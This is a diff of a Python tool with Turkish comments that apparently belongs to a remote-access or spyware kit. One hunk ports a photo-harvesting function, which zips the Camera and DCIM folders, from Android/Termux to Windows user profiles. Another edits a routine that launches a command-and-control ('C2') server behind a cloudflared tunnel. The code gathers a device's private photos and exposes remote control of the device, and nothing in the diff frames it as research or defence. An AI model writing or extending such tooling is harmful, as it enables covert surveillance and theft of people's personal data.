@@ -15,7 +15,6 @@ import time
 import json
 import subprocess
 import uuid
-import subprocess  # V1.600.0: subprocess eklendi (termux_widget için)
 from rich.console import Console
 from rich.panel import Panel
 from rich import box
@@ -203,7 +202,11 @@ def galeri_cek_zip():
     import zipfile
     from datetime import datetime
 
-    storage = os.path.expanduser("~/storage/shared")
+    # V2.100.0: Windows'ta ~/storage/shared yok — kullanıcı profil dizinleri
+    if os.name == "nt":
+        storage = os.path.expandvars("%USERPROFILE%")
+    else:
+        storage = os.path.expanduser("~/storage/shared")
     kaynaklar = [
         ("Kamera",    f"{storage}/DCIM/Camera"),
         ("DCIM",      f"{storage}/DCIM"),
@@ -412,7 +415,6 @@ def c2_tunel_hazirla(console=None):
         return None
     try:
         import c2_sunucu as _c2
-        port = getattr(_c2, "C2_PORT", 8443)
         if console:
             console.print("  [dim]C2 sunucusu + tünel açılıyor...[/]")
         if not _c2.c2_baslat(cloudflared=True):
